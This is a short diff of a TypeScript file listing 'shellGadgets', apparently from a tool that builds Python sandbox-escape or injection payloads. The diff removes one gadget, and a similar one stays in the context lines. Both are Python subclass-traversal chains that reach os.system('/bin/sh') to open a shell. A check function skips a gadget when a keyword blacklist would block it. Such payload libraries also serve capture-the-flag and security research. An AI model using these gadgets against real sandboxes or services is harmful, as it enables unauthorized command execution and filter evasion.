@@ -253,18 +253,6 @@ export const shellGadgets: Gadget[] = [
     },
   },
   {
-    id: 'shell_self_dict_subclass_os_system',
-    description: '{}.__class__.__bases__[0].__subclasses__()[133].__init__.__globals__[\'__builtins__\'][\'__import__\'](\'os\').system(\'/bin/sh\') — dict subclass chain to os.system shell',
-    produces: 'shell',
-    requires: {},
-    template: "{}.__class__.__bases__[0].__subclasses__()[133].__init__.__globals__['__builtins__']['__import__']('os').system('/bin/sh')",
-    priority: 9,
-    check: (limitations) => {
-      if (limitations.keywordBlacklist?.includes('__builtins__')) return false;
-      return true;
-    },
-  },
-  {
     id: 'shell_self_str_subclass_os_system',
     description: '\'\'.__class__.__bases__[0].__subclasses__()[133].__init__.__globals__[\'__builtins__\'][\'__import__\'](\'os\').system(\'/bin/sh\') — string subclass chain to os.system shell',
     produces: 'shell',
